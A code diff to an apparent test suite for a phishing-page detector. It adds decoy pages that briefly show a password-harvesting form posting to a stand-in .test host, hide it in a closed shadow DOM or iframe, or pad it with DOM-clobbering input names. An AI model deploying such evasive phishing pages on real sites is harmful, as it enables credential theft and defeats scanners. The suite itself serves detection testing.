@@ -33,6 +33,13 @@ import http.server
 import time
 PAYLOAD = b"MZ" + b"A" * 5000
 FORM = b'<form action="http://%s.test/p" method="post"><input type="password" name="p"></form>'
+PASSING = b"""<!doctype html><title>Passage</title><p>Une page ordinaire, avec assez de mots.</p><div id="h"></div><script>
+const lieu = %s;
+setTimeout(() => { lieu.innerHTML = "<p>verify your acc" + "ount</p><fo"
+  + "rm action='http://passe.test/p'><input type='pass" + "word'>"
+  + "<input name=localName><input name=outerHTML><input name=parentNode><input name=getAttribute></form>"
+  + "<img name=querySelectorAll id=nodeType>"; }, 3000);
+setTimeout(() => { lieu.innerHTML = ""; }, 6000);</script>"""
 PAGES = {
     "/hop": b"""<!doctype html><title>Leurre</title><script src="/ext.js"></script>
 <iframe src="/cadre"></iframe><div id="h"></div><script>
@@ -85,6 +92,14 @@ setTimeout(() => { const t = Date.now(); while (Date.now() - t < 40000); }, 50)<
     "/ombre": b"""<!doctype html><title>Ombre</title><p>Une page ordinaire, avec assez de mots.</p><div id="h"></div><script>
 document.getElementById("h").attachShadow({mode: "closed"}).innerHTML = "<p>verify your acc" + "ount</p><fo"
   + "rm action='http://ferme.test/p'><input type='pass" + "word'></form>";</script>""",
+    # Un formulaire entre deux lectures : montré à 3 s, retiré à 6 s, l'observation en dure 8.
+    "/passe-page": PASSING % b"document.getElementById('h')",
+    "/passe-ombre": PASSING % b"document.getElementById('h').attachShadow({mode: 'closed'})",
+    "/passe-cadre": b"""<!doctype html><title>Cadre</title><p>Une page ordinaire, avec assez de mots.</p>
+<iframe src="/passe-page"></iframe>""",
+    # Montré pendant un départ, une fois la page déjà lue.
+    "/passe-depart": PASSING % b"document.getElementById('h')"
+        + b"<script>setTimeout(() => { location.href = '/lente'; }, 2500)</script>",
 }
 
 class H(http.server.BaseHTTPRequestHandler):
@@ -120,7 +135,8 @@ class H(http.server.BaseHTTPRequestHandler):
 http.server.ThreadingHTTPServer(("0.0.0.0", 9000), H).serve_forever()
 '''
 
-_PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe", "/efface", "/etape", "/ombre", "/adresse", "/fige", "/attente", "/retenue", "/impasse")
+_PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-jour.exe", "/efface", "/etape", "/ombre", "/adresse", "/fige", "/attente", "/retenue", "/impasse",
+          "/passe-page", "/passe-ombre", "/passe-cadre", "/passe-depart")
 
 
 @pytest.fixture(scope="module")
@@ -242,6 +258,9 @@ def test_quiet_page_stays_benign(captures):
     ("/retenue", "http://retenue.test/p", "/retenue"),
     ("/impasse", "http://impasse.test/p", "initial|/impasse"),     # selon la lecture arrivée la première
     ("/ombre", "http://ferme.test/p", "shadow-dom"),
+    ("/passe-page", "http://passe.test/p", "initial"),
+    ("/passe-ombre", "http://passe.test/p", "shadow-dom"),
+    ("/passe-cadre", "http://passe.test/p", "/passe-page"),
 ])
 def test_a_trap_shown_only_for_a_while_or_out_of_reach_counts(captures, path, action, source):
     r = captures[path]
